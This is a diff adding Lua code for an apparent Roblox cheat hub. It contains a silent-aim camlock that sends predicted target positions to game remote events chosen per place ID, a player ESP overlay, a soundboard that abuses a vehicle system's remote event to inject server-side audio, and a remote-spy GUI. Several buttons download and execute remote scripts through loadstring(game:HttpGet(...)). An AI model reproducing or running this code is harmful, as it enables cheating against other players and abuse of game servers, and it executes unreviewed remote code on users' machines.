+                if Distance < ShortestDistance and Distance <= getgenv().Wraith['Camlock']['Fov']['Radius'] * 3.067 then
+                    ClosestPlayer = Player
+                    ShortestDistance = Distance
+                end
+            end
+        end
+    end
+    return ClosestPlayer
+end
+
+-- Prediction
+local function PredictPosition(Target)
+    if Target and Target.Character and Target.Character:FindFirstChild(getgenv().Wraith.Camlock['Hit']) then
+        local TargetPart = Target.Character[getgenv().Wraith.Camlock['Hit']]
+        local Position, Velocity
+
+        if CheckAntiAim(Target) then
+            local character = Target.Character
+            local humanoid = character:FindFirstChildOfClass("Humanoid")
+            if humanoid then
+                local MoveDirection = humanoid.MoveDirection
+                local walkSpeed = humanoid.WalkSpeed
+                Velocity = MoveDirection * walkSpeed
+                Position = character.HumanoidRootPart.Position
+            else
+                Position = TargetPart.Position
+                Velocity = TargetPart.Velocity
+            end
+        else
+            Position = TargetPart.Position
+            Velocity = TargetPart.Velocity
+        end
+
+        local Prediction
+        local humanoid = Target.Character:FindFirstChildOfClass("Humanoid")
+        if humanoid and (humanoid:GetState() == Enum.HumanoidStateType.Jumping or humanoid:GetState() == Enum.HumanoidStateType.Freefall) then
+            Prediction = getgenv().Wraith['Camlock']['Prediction']['Vertical']
+        else
+            Prediction = getgenv().Wraith['Camlock']['Prediction']['Horizontal']
+        end
+
+        return Position + (Velocity * Prediction)
+    end
+    return nil
+end
+
+-- Remote Event
+local function GetEvent()
+    for _, v in pairs(ReplicatedStorage:GetChildren()) do
+        if v.Name == "MainEvent" or v.Name == "Bullets" or v.Name == ".gg/VXTS" or v.Name == "Remote" or v.Name == "MAINEVENT" or v.Name == ".gg/VXTS" then
+            return v
+        end
+    end
+end
+
+local function GetArgs()
+    local PlaceId = game.PlaceId
+    if PlaceId == 2788229376 or PlaceId == 4106313503 or PlaceId == 11143225577 or PlaceId == 17319408836 or PlaceId == 18110728826 then
+        return "UpdateMousePos"
+    elseif PlaceId == 5602055394 or PlaceId == 7951883376 then
+        return "MousePos"
+    elseif PlaceId == 10100958808 or PlaceId == 12645617354 or PlaceId == 14171242539 or PlaceId == 14412436145 or PlaceId == 14412355918 or PlaceId == 14413720089 or PlaceId == 17403265390 or PlaceId == 17403166075 or PlaceId == 17403262882 or PlaceId == 15186202290 or PlaceId == 15763494605 then
+        return "MOUSE"
+    elseif PlaceId == 9825515356 then
+        return "MousePosUpdate"
+    elseif PlaceId == 15166543806 then
+        return "MoonUpdateMousePos"
+    elseif PlaceId == 16033173781 or PlaceId == 7213786345 then
+        return "UpdateMousePosI"
+    else
+        return "UpdateMousePos"
+    end
+end
+
+-- Right click hold aimbot
+UserInputService.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton2 then
+        CamlockState = true
+        Target = GetClosestToCenter()
+    end
+end)
+
+UserInputService.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton2 then
+        CamlockState = false
+        Target = nil
+    end
+end)
+
+RunService.RenderStepped:Connect(function()
+    if CamlockState and Target and Target.Character and Target.Character:FindFirstChild(getgenv().Wraith.Camlock['Hit']) then
+        local predictedPosition = PredictPosition(Target)
+        if predictedPosition then
+            local targetPosition = predictedPosition + Vector3.new(0, getgenv().Wraith['Camlock']['Offset']['Vertical'], 0)
+            if getgenv().Wraith['Camlock']['Smoothness']['Enabled'] then
+                Camera.CFrame = Camera.CFrame:Lerp(CFrame.new(Camera.CFrame.Position, targetPosition), getgenv().Wraith['Camlock']['Smoothness']['Amount'])
+            else
+                Camera.CFrame = CFrame.new(Camera.CFrame.Position, targetPosition)
+            end
+            local Event = GetEvent()
+            if Event then
+                Event:FireServer(GetArgs(), predictedPosition)
+            end
+        end
+    end
+end)
+
+-- FOV & Tracer
+local FOVCircle = Drawing.new("Circle")
+FOVCircle.Thickness = 1
+FOVCircle.NumSides = 50
+FOVCircle.Filled = false
+
+local Tracer = Drawing.new("Line")
+Tracer.Thickness = 1
+
+RunService.RenderStepped:Connect(function()
+    FOVCircle.Visible = getgenv().Wraith['Camlock']['Fov']['Visible']
+    FOVCircle.Radius = getgenv().Wraith['Camlock']['Fov']['Radius'] * 3.067
+    FOVCircle.Color = getgenv().Wraith['Camlock']['Fov']['Color']
+    
+    if CamlockState and getgenv().Wraith['Camlock']['Fov']['Stick'] and Target and Target.Character and Target.Character:FindFirstChild(getgenv().Wraith.Camlock['Hit']) then
+        local targetPosition, onScreen = Camera:WorldToViewportPoint(Target.Character[getgenv().Wraith.Camlock['Hit']].Position)
+        if onScreen then
+            FOVCircle.Position = Vector2.new(targetPosition.X, targetPosition.Y)
+        else
+            FOVCircle.Position = Vector2.new(Camera.ViewportSize.X / 2, Camera.ViewportSize.Y / 2)
+        end
+    else
+        FOVCircle.Position = Vector2.new(Camera.ViewportSize.X / 2, Camera.ViewportSize.Y / 2)
+    end
+
+    if CamlockState and Target and Target.Character and Target.Character:FindFirstChild(getgenv().Wraith.Camlock['Hit']) and getgenv().Wraith['Camlock']['Tracer']['Visible'] then
+        local targetPosition, onScreen = Camera:WorldToViewportPoint(Target.Character[getgenv().Wraith.Camlock['Hit']].Position)
+        if onScreen then
+            Tracer.From = Vector2.new(Camera.ViewportSize.X / 2, Camera.ViewportSize.Y / 2)
+            Tracer.To = Vector2.new(targetPosition.X, targetPosition.Y)
+            Tracer.Color = getgenv().Wraith['Camlock']['Tracer']['Color']
+            Tracer.Visible = true
+        else
+            Tracer.Visible = false
+        end
+    else
+        Tracer.Visible = false
+    end
+end)
+end)
+
+Main:addButton("AIMBOT FOR PC/ALADIA", function()
+    local CFG = {
+    AimKey = Enum.UserInputType.MouseButton2,
+    AimPart = "Head",
+    TeamCheck = false,
+    FOV_RADIUS = 60,
+    MaxDistance = 2000,
+    ESP = {
+        Enabled = true,
+        ShowTracers = true,
+        ShowHeadDot = true,
+        ShowNames = true,
+        HeadDotRadius = 3,
+        InFOVColor = Color3.fromRGB(80, 255, 120),
+        OutFOVColor = Color3.fromRGB(255, 90, 90),
+        NameColor = Color3.fromRGB(255,255,255),
+        LineThickness = 1,
+    }
+}
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local UserInputService = game:GetService("UserInputService")
+local Camera = workspace.CurrentCamera
+local LocalPlayer = Players.LocalPlayer
+
+local Holding = false
+
+local FOVCircle = Drawing.new("Circle")
+FOVCircle.Visible = true
+FOVCircle.Radius = CFG.FOV_RADIUS
+FOVCircle.Color = Color3.fromRGB(255,255,255)
+FOVCircle.Thickness = 1
+FOVCircle.Filled = false
+FOVCircle.Transparency = 1
+
+local ESPMap = {}
+
+local function destroyESP(p)
+    local pack = ESPMap[p]
+    if not pack then return end
+    for _, obj in pairs(pack) do
+        if typeof(obj) == "table" and obj.Remove then
+            pcall(function() obj:Remove() end)
+        end
+    end
+    ESPMap[p] = nil
+end
+
+local function makeESP(p)
+    if not CFG.ESP.Enabled or ESPMap[p] then return end
+    local pack = {}
+    if CFG.ESP.ShowTracers then
+        local line = Drawing.new("Line")
+        line.Thickness = CFG.ESP.LineThickness
+        line.Visible = false
+        pack.line = line
+    end
+    if CFG.ESP.ShowHeadDot then
+        local dot = Drawing.new("Circle")
+        dot.Radius = CFG.ESP.HeadDotRadius
+        dot.Filled = true
+        dot.Thickness = 1
+        dot.Visible = false
+        pack.dot = dot
+    end
+    if CFG.ESP.ShowNames then
+        local txt = Drawing.new("Text")
+        txt.Size = 13
+        txt.Center = true
+        txt.Outline = true
+        txt.Color = CFG.ESP.NameColor
+        txt.Visible = false
+        pack.name = txt
+    end
+    ESPMap[p] = pack
+end
+
+local function isValidTarget(plr)
+    if plr == LocalPlayer then return false end
+    if CFG.TeamCheck and plr.Team == LocalPlayer.Team then return false end
+    local char = plr.Character
+    if not char then return false end
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    if not hum or hum.Health <= 0 then return false end
+    local part = char:FindFirstChild(CFG.AimPart)
+    if not part then return false end
+    if (Camera.CFrame.Position - part.Position).Magnitude > CFG.MaxDistance then return false end
+    return true
+end
+
+local function getClosestInFOV()
+    local mousePos = UserInputService:GetMouseLocation()
+    local best, bestDist, bestHead = nil, CFG.FOV_RADIUS, nil
+
+    for _, plr in ipairs(Players:GetPlayers()) do
+        if isValidTarget(plr) then
+            local head = plr.Character[CFG.AimPart]
+            local v3, onScreen = Camera:WorldToViewportPoint(head.Position)
+            if onScreen then
+                local dist = (Vector2.new(v3.X, v3.Y) - mousePos).Magnitude
+                if dist < bestDist then
+                    bestDist = dist
+                    best = plr
+                    bestHead = head
+                end
+            end
+        end
+    end
+    return best, bestHead
+end
+
+local function updateESP()
+    local mousePos = UserInputService:GetMouseLocation()
+    local screenSize = Camera.ViewportSize
+    local bottomCenter = Vector2.new(screenSize.X/2, screenSize.Y)
+
+    for _, plr in ipairs(Players:GetPlayers()) do
+        if plr ~= LocalPlayer then
+            if CFG.ESP.Enabled then
+                makeESP(plr)
+            end
+            local pack = ESPMap[plr]
+            if pack then
+                local visible = false
+                if isValidTarget(plr) then
+                    local head = plr.Character[CFG.AimPart]
+                    local v3, onScreen = Camera:WorldToViewportPoint(head.Position)
+                    if onScreen then
+                        visible = true
+                        local head2D = Vector2.new(v3.X, v3.Y)
+                        local inFOV = (head2D - mousePos).Magnitude <= CFG.FOV_RADIUS
+                        local color = inFOV and CFG.ESP.InFOVColor or CFG.ESP.OutFOVColor
+
+                        if pack.dot then
+                            pack.dot.Position = head2D
+                            pack.dot.Color = color
+                            pack.dot.Visible = true
+                        end
+
+                        if pack.line then
+                            pack.line.From = bottomCenter
+                            pack.line.To = head2D
+                            pack.line.Color = color
+                            pack.line.Visible = true
+                        end
+
+                        if pack.name then
+                            pack.name.Text = plr.Name
+                            pack.name.Position = head2D + Vector2.new(0, -18)
+                            pack.name.Visible = true
+                        end
+                    end
+                end
+
+                if not visible then
+                    if pack.dot then pack.dot.Visible = false end
+                    if pack.line then pack.line.Visible = false end
+                    if pack.name then pack.name.Visible = false end
+                end
+            end
+        end
+    end
+end
+
+local function hookPlayer(p)
+    if p == LocalPlayer then return end
+    makeESP(p)
+    p.CharacterAdded:Connect(function(char)
+        char:WaitForChild(CFG.AimPart, 5)
+    end)
+end
+
+for _, p in ipairs(Players:GetPlayers()) do hookPlayer(p) end
+Players.PlayerAdded:Connect(hookPlayer)
+Players.PlayerRemoving:Connect(function(p) destroyESP(p) end)
+
+UserInputService.InputBegan:Connect(function(i, gpe)
+    if gpe then return end
+    if i.UserInputType == CFG.AimKey then
+        Holding = true
+    end
+end)
+UserInputService.InputEnded:Connect(function(i)
+    if i.UserInputType == CFG.AimKey then
+        Holding = false
+    end
+end)
+
+RunService.RenderStepped:Connect(function()
+    local mousePos = UserInputService:GetMouseLocation()
+    FOVCircle.Position = mousePos
+
+    updateESP()
+
+    if Holding then
+        local _, head = getClosestInFOV()
+        if head then
+            Camera.CFrame = CFrame.new(Camera.CFrame.Position, head.Position)
+        end
+    end
+end)
+end)
+
+Main:addButton("SOUNDBOARD", function()
+    local player = game:GetService("Players").LocalPlayer
+local replicatedStorage = game:GetService("ReplicatedStorage")
+local workspace = game:GetService("Workspace")
+local TweenService = game:GetService("TweenService")
+
+local InjectTo = game:GetService("TestService")
+
+local specialChars = "1234567890QWRYUIOPASDFGHJKLZXVBMN+×÷=/_<>,!@#$%^&*?`~\\|{}€£¥₩qwertyuiopasdfghjklzxcvbnm"
+local randomName = nil
+
+local function generateRandomName()
+    local length = math.random(5, 10)
+    local name = ""
+    for i = 1, length do
+        local index = math.random(1, #specialChars)
+        name = name .. specialChars:sub(index, index)
+    end
+    return name
+end
+
+local function findRemoteEvent(name, parent)
+    for _, child in ipairs(parent:GetDescendants()) do
+        if child:IsA("RemoteEvent") and child.Name == name then
+            return child
+        end
+    end
+    return nil
+end
+
+local function getRemoteEvent()
+    return findRemoteEvent("AC6_FE_Sounds", replicatedStorage) or findRemoteEvent("AC6_FE_Sounds", workspace)
+end
+
+local function playSound(soundId)
+    local sound = Instance.new("Sound")
+    sound.SoundId = soundId
+    sound.Volume = 1
+    sound.PlayOnRemove = true
+    sound.Parent = gethui() or game:GetService("CoreGui").RobloxGui
+    sound:Destroy()
+end
+
+local function ExtraDetail(UI)
+    Instance.new("UICorner", UI)
+    local Stroke = Instance.new("UIStroke", UI)
+    Stroke.ApplyStrokeMode = "Border"
+end
+
+local NotificationLibrary = loadstring(game:HttpGet("https://raw.githubusercontent.com/IceMinisterq/Notification-Library/Main/Library.lua"))()
+
+local remote = getRemoteEvent()
+
+if remote then    
+    playSound("rbxassetid://2084290015")
+    NotificationLibrary:SendNotification("Success", "SUCCESSFULLY ATTACHED TO AC6  enjoy playing audio Server-Side :3 ", 4)
+
+    local gui = Instance.new("ScreenGui")
+    gui.Name = "PUT_THE_PHONE_DOWN!THIS_IS_FOR_MY_SAFETY!"
+    gui.Parent = gethui() or game:GetService("CoreGui").RobloxGui
+
+    local mainFrame = Instance.new("Frame", gui)
+    mainFrame.Size = UDim2.new(0, 300, 0, 200)
+    mainFrame.Position = UDim2.new(0.5, -150, 0.5, -100)
+    mainFrame.BackgroundColor3 = Color3.fromRGB(200, 200, 200)
+    mainFrame.BorderSizePixel = 2
+    mainFrame.Active = true
+    Instance.new("UIDragDetector",mainFrame)
+
+    local titleBar = Instance.new("Frame", mainFrame)
+    titleBar.Size = UDim2.new(1, 0, 0, 25)
+    titleBar.BackgroundColor3 = Color3.fromRGB(150, 150, 150)
+    titleBar.BorderSizePixel = 1
+
+    local titleLabel = Instance.new("TextLabel", titleBar)
+    titleLabel.Size = UDim2.new(1, -50, 1, 0)
+    titleLabel.Position = UDim2.new(0, 5, 0, 0)
+    titleLabel.Text = "VXTS SOUNDBOARD"
+    titleLabel.TextColor3 = Color3.fromRGB(0, 0, 0)
+    titleLabel.TextSize = 18
+    titleLabel.BackgroundTransparency = 1
+    titleLabel.Font = Enum.Font.SourceSansBold
+    titleLabel.TextXAlignment = Enum.TextXAlignment.Left
+
+    local closeButton = Instance.new("TextButton", titleBar)
+    closeButton.Size = UDim2.new(0, 25, 1, 0)
+    closeButton.Position = UDim2.new(1, -30, 0, 0)
+    closeButton.Text = "X"
+    closeButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+    closeButton.BackgroundColor3 = Color3.fromRGB(200, 50, 50)
+    closeButton.Font = Enum.Font.SourceSansBold
+    closeButton.TextSize = 18
+    closeButton.MouseButton1Click:Connect(function()
+        gui:Destroy()
+    end)
+
+    local minimizeButton = Instance.new("TextButton", titleBar)
+    minimizeButton.Size = UDim2.new(0, 25, 1, 0)
+    minimizeButton.Position = UDim2.new(1, -60, 0, 0)
+    minimizeButton.Text = "-"
+    minimizeButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+    minimizeButton.BackgroundColor3 = Color3.fromRGB(150, 150, 150)
+    minimizeButton.Font = Enum.Font.SourceSansBold
+    minimizeButton.TextSize = 18
+
+    local textBox = Instance.new("TextBox", mainFrame)
+    textBox.Size = UDim2.new(0.8, 0, 0.2, 0)
+    textBox.Position = UDim2.new(0.1, 0, 0.2, 0)
+    textBox.PlaceholderText = "[Music ID here]"
+    textBox.Text = ""
+    textBox.TextColor3 = Color3.fromRGB(0, 0, 0)
+    textBox.TextSize = 16
+    textBox.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    textBox.BorderSizePixel = 1
+    textBox.Font = Enum.Font.SourceSans
+    ExtraDetail(textBox)
+
+    local playButton = Instance.new("TextButton", mainFrame)
+    playButton.Size = UDim2.new(0.4, 0, 0.2, 0)
+    playButton.Position = UDim2.new(0.3, 0, 0.45, 0)
+    playButton.Text = "START"
+    playButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+    playButton.BackgroundColor3 = Color3.fromRGB(100, 100, 100)
+    playButton.Font = Enum.Font.SourceSansBold
+    playButton.TextSize = 18
+    Instance.new("UICorner", playButton)
+
+    local loopLabel = Instance.new("TextLabel", mainFrame)
+    loopLabel.Size = UDim2.new(0.2, 0, 0.05, 0)
+    loopLabel.Position = UDim2.new(0.32, 0, 0.94, 0)
+    loopLabel.Text = "LoopSong? "
+    loopLabel.TextColor3 = Color3.fromRGB(0, 0, 0)
+    loopLabel.TextSize = 12
+    loopLabel.BackgroundTransparency = 1
+    loopLabel.Font = Enum.Font.SourceSans
+    loopLabel.TextXAlignment = Enum.TextXAlignment.Right
+
+    local loopButton = Instance.new("TextButton", mainFrame)
+    loopButton.Size = UDim2.new(0.1, 0, 0.05, 0)
+    loopButton.Position = UDim2.new(0.52, 0, 0.94, 0)
+    loopButton.Text = "true"
+    loopButton.TextColor3 = Color3.fromRGB(0, 255, 0)
+    loopButton.BackgroundTransparency = 1
+    loopButton.Font = Enum.Font.SourceSansBold
+    loopButton.TextSize = 12
+    loopButton.TextXAlignment = Enum.TextXAlignment.Left
+
+    local loopEnabled = true
+
+    loopButton.MouseButton1Click:Connect(function()
+        loopEnabled = not loopEnabled
+        if loopEnabled then
+            loopButton.Text = "true"
+            loopButton.TextColor3 = Color3.fromRGB(0, 255, 0)
+        else
+            loopButton.Text = "false"
+            loopButton.TextColor3 = Color3.fromRGB(255, 0, 0)
+        end
+    end)
+
+    local volumeBox = Instance.new("TextBox", mainFrame)
+    volumeBox.Size = UDim2.new(0.35, 0, 0.2, 0)
+    volumeBox.Position = UDim2.new(0.1, 0, 0.7, 0)
+    volumeBox.PlaceholderText = "[Volume]"
+    volumeBox.Text = ""
+    volumeBox.TextColor3 = Color3.fromRGB(0, 0, 0)
+    volumeBox.TextSize = 16
+    volumeBox.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    volumeBox.BorderSizePixel = 1
+    volumeBox.Font = Enum.Font.SourceSans
+    volumeBox.ClearTextOnFocus = false
+    ExtraDetail(volumeBox)
+
+    local pitchBox = Instance.new("TextBox", mainFrame)
+    pitchBox.Size = UDim2.new(0.35, 0, 0.2, 0)
+    pitchBox.Position = UDim2.new(0.55, 0, 0.7, 0)
+    pitchBox.PlaceholderText = "[Pitch]"
+    pitchBox.Text = ""
+    pitchBox.TextColor3 = Color3.fromRGB(0, 0, 0)
+    pitchBox.TextSize = 16
+    pitchBox.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    pitchBox.BorderSizePixel = 1
+    pitchBox.Font = Enum.Font.SourceSans
+    pitchBox.ClearTextOnFocus = false
+    ExtraDetail(pitchBox)
+
+    local isMinimized = false
+    local lastPosition = UDim2.new(0.5, -150, 0.5, -100)
+
+    local function toggleVisibility(visible)
+        textBox.Visible = visible
+        playButton.Visible = visible
+        volumeBox.Visible = visible
+        pitchBox.Visible = visible
+        loopLabel.Visible = visible
+        loopButton.Visible = visible
+    end
+
+    minimizeButton.MouseButton1Click:Connect(function()
+        if isMinimized then
+            lastPosition = mainFrame.Position
+            toggleVisibility(true)
+            local expandTween = TweenService:Create(mainFrame, TweenInfo.new(0.5, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {
+                Size = UDim2.new(0, 300, 0, 200),
+                Position = lastPosition
+            })
+            expandTween:Play()
+        else
+            lastPosition = mainFrame.Position
+            toggleVisibility(false)
+            local minimizeTween = TweenService:Create(mainFrame, TweenInfo.new(0.5, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {
+                Size = UDim2.new(0, 300, 0, 25),
+                Position = UDim2.new(lastPosition.X.Scale, lastPosition.X.Offset, lastPosition.Y.Scale, lastPosition.Y.Offset)
+            })
+            minimizeTween:Play()
+        end
+        isMinimized = not isMinimized
+        playSound("rbxassetid://243152215")
+        playSound("rbxassetid://145487017")
+    end)
+
+    playButton.MouseButton1Click:Connect(function()
+        if not randomName then
+            randomName = generateRandomName()
+        end
+
+        local musicId = textBox.Text
+        local volume = tonumber(volumeBox.Text) or 1
+        local pitch = tonumber(pitchBox.Text) or 1
+        local assetId = "rbxassetid://" .. musicId
+
+        local success, err = pcall(function()
+            local currentRemote = getRemoteEvent()
+            if currentRemote then
+                local args = {
+                    [1] = "newSound",
+                    [2] = randomName,
+                    [3] = InjectTo,
+                    [4] = assetId,
+                    [5] = pitch,
+                    [6] = volume,
+                    [7] = loopEnabled
+                }
+                currentRemote:FireServer(unpack(args))
+                currentRemote:FireServer("playSound", randomName)
+            else
+                warn("erm... Erorr? tf did the RemoteEvent went?")
+            end
+        end)
+
+        if not success then
+            playSound("rbxassetid://9066167010")
+            NotificationLibrary:SendNotification("Error", "Lost Connection to AC6 (Disconnect, may happen if the vehicle de-spawned", 5)
+        else
+            playSound("rbxassetid://156785206")
+        end
+    end)
+else
+    playSound("rbxassetid://9066167010")
+    NotificationLibrary:SendNotification("Error", "Couldn't Find AC6... (Are you Sure your in a game that uses AC6?)", 5)
+end
+end)
+
+Main:addButton("SPY V2", function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/arksynx/main/refs/heads/main/spy.lua"))()
+end)
+
+Main:addButton("REMOTE SPY", function()
+    local G2L = {};
+
+_G.Code = ""
+
+G2L["1"] = Instance.new("ScreenGui", game.CoreGui);
+G2L["1"]["Name"] = [[SCAR SPY]];
+G2L["1"]["ResetOnSpawn"] = false
+G2L["1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+
+G2L["2"] = Instance.new("Frame", G2L["1"]);
+G2L["2"]["BorderSizePixel"] = 0;
+G2L["2"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["2"]["Size"] = UDim2.new(0, 425, 0, 253);
+G2L["2"]["Position"] = UDim2.new(0.02067, 0, 0.17804, 0);
+G2L["2"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+
+G2L["3"] = Instance.new("Frame", G2L["2"]);
+G2L["3"]["BorderSizePixel"] = 0;
+G2L["3"]["BackgroundColor3"] = Color3.fromRGB(38, 36, 39);
+G2L["3"]["Size"] = UDim2.new(0, 425, 0, 18);
+G2L["3"]["Position"] = UDim2.new(0, 0, -0.00378, 0);
+G2L["3"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["3"]["Name"] = [[TopBar]];
+
+G2L["4"] = Instance.new("TextLabel", G2L["3"]);
+G2L["4"]["BorderSizePixel"] = 0;
+G2L["4"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["4"]["TextSize"] = 14;
+G2L["4"]["FontFace"] = Font.new([[rbxasset://fonts/families/Arial.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["4"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["4"]["BackgroundTransparency"] = 1;
+G2L["4"]["Size"] = UDim2.new(0, 58, 0, 14);
+G2L["4"]["BorderColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["4"]["Text"] = [[Remote Spy]];
+G2L["4"]["Name"] = [[Name]];
+G2L["4"]["Position"] = UDim2.new(0.020, 0, 0.07, 0);
+
+G2L["5"] = Instance.new("TextButton", G2L["3"]);
+G2L["5"]["BorderSizePixel"] = 0;
+G2L["5"]["TextStrokeColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["5"]["TextSize"] = 21;
+G2L["5"]["TextColor3"] = Color3.fromRGB(205, 205, 205);
+G2L["5"]["BackgroundColor3"] = Color3.fromRGB(38, 36, 39);
+G2L["5"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["5"]["RichText"] = true;
+G2L["5"]["Size"] = UDim2.new(0, 24, 0, 18);
+G2L["5"]["Name"] = [[X]];
+G2L["5"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["5"]["Text"] = [[X]];
+G2L["5"]["Position"] = UDim2.new(0.94353, 0, 0, 0);
+
+G2L["6"] = Instance.new("Frame", G2L["2"]);
+G2L["6"]["BorderSizePixel"] = 0;
+G2L["6"]["BackgroundColor3"] = Color3.fromRGB(75, 75, 75);
+G2L["6"]["Size"] = UDim2.new(0, 273, 0, 106);
+G2L["6"]["Position"] = UDim2.new(0.35765, 0, 0.58103, 0);
+G2L["6"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["6"]["Name"] = [[Buttons]];
+
+G2L["7"] = Instance.new("TextButton", G2L["6"]);
+G2L["7"]["TextSize"] = 14;
+G2L["7"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["7"]["BackgroundColor3"] = Color3.fromRGB(27, 27, 29);
+G2L["7"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["7"]["Size"] = UDim2.new(0, 93, 0, 17);
+G2L["7"]["Name"] = [[CopyR]];
+G2L["7"]["BorderColor3"] = Color3.fromRGB(139, 139, 139);
+G2L["7"]["Text"] = [[Copy Remote]];
+G2L["7"]["Position"] = UDim2.new(0.32967, 0, 0.08491, 0);
+
+G2L["8"] = Instance.new("TextLabel", G2L["7"]);
+G2L["8"]["BorderSizePixel"] = 0;
+G2L["8"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["8"]["TextSize"] = 14;
+G2L["8"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["8"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["8"]["Size"] = UDim2.new(0, 8, 0, 17);
+G2L["8"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["8"]["Text"] = [[]];
+G2L["8"]["Name"] = [[Border]];
+
+G2L["9"] = Instance.new("TextButton", G2L["6"]);
+G2L["9"]["TextSize"] = 14;
+G2L["9"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["9"]["BackgroundColor3"] = Color3.fromRGB(27, 27, 29);
+G2L["9"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["9"]["Size"] = UDim2.new(0, 83, 0, 17);
+G2L["9"]["Name"] = [[CopyC]];
+G2L["9"]["BorderColor3"] = Color3.fromRGB(139, 139, 139);
+G2L["9"]["Text"] = [[Copy Code]];
+G2L["9"]["Position"] = UDim2.new(0, 0, 0.08491, 0);
+
+G2L["9"].MouseButton1Click:Connect(function()
+
+
+	if setclipboard then
+
+	setclipboard(_G.Code)
+
+	else
+		print("Your executer doesn't support clipboard")
+	end
+end)
+
+G2L["a"] = Instance.new("TextLabel", G2L["9"]);
+G2L["a"]["BorderSizePixel"] = 0;
+G2L["a"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["a"]["TextSize"] = 14;
+G2L["a"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["a"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["a"]["Size"] = UDim2.new(0, 8, 0, 17);
+G2L["a"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["a"]["Text"] = [[]];
+G2L["a"]["Name"] = [[Border]];
+
+G2L["b"] = Instance.new("TextButton", G2L["6"]);
+G2L["b"]["TextSize"] = 14;
+G2L["b"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["b"]["BackgroundColor3"] = Color3.fromRGB(27, 27, 29);
+G2L["b"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["b"]["Size"] = UDim2.new(0, 81, 0, 17);
+G2L["b"]["Name"] = [[Run]];
+G2L["b"]["BorderColor3"] = Color3.fromRGB(139, 139, 139);
+G2L["b"]["Text"] = [[Run Code]];
+G2L["b"]["Position"] = UDim2.new(0.7033, 0, 0.08491, 0);
+
+G2L["c"] = Instance.new("TextLabel", G2L["b"]);
+G2L["c"]["BorderSizePixel"] = 0;
+G2L["c"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["c"]["TextSize"] = 14;
+G2L["c"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["c"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["c"]["Size"] = UDim2.new(0, 8, 0, 17);
+G2L["c"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["c"]["Text"] = [[]];
+G2L["c"]["Name"] = [[Border]];
+
+G2L["d2"] = Instance.new("TextButton", G2L["6"]);
+G2L["d2"]["TextSize"] = 14;
+G2L["d2"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["d2"]["BackgroundColor3"] = Color3.fromRGB(27, 27, 29);
+G2L["d2"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["d2"]["Size"] = UDim2.new(0, 83, 0, 17);
+G2L["d2"]["Name"] = [[Clear]];
+G2L["d2"]["BorderColor3"] = Color3.fromRGB(139, 139, 139);
+G2L["d2"]["Text"] = [[Clear Output]];
+G2L["d2"]["Position"] = UDim2.new(0, 0, 0.33962, 0);
+
+G2L["e2"] = Instance.new("TextLabel", G2L["d2"]);
+G2L["e2"]["BorderSizePixel"] = 0;
+G2L["e2"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["e2"]["TextSize"] = 14;
+G2L["e2"]["FontFace"] = Font.new([[rbxasset://fonts/families/SourceSansPro.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["e2"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["e2"]["Size"] = UDim2.new(0, 8, 0, 17);
+G2L["e2"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["e2"]["Text"] = [[]];
+G2L["e2"]["Name"] = [[Border]];
+
